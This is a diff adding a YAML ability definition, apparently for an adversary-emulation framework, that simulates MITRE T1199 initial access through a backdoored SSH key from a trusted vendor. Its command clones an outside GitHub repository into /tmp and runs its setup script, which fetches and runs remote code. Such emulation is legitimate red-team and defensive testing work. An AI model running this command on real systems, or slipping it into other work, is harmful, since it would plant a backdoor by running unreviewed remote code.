@@ -1,0 +1,14 @@
+id: req-t1199
+name: T1199 Trusted Relationship Setup
+description: Simulates an Initial Access vector via a backdoored SSH key from a trusted third-party vendor.
+tactic: initial-access
+technique_id: T1199
+technique_name: Trusted Relationship
+sub_technique: 
+tag: mitre
+executors:
+- name: sh
+  platform: linux
+  command: rm -rf /tmp/IA_Repo; git clone https://github.com/hacktifytechnologies/Initial-Access.git /tmp/IA_Repo; chmod +x /tmp/IA_Repo/T1199-Trusted_Relationship/setup.sh; /tmp/IA_Repo/T1199-Trusted_Relationship/setup.sh
+  payloads: []
+  parsers: []
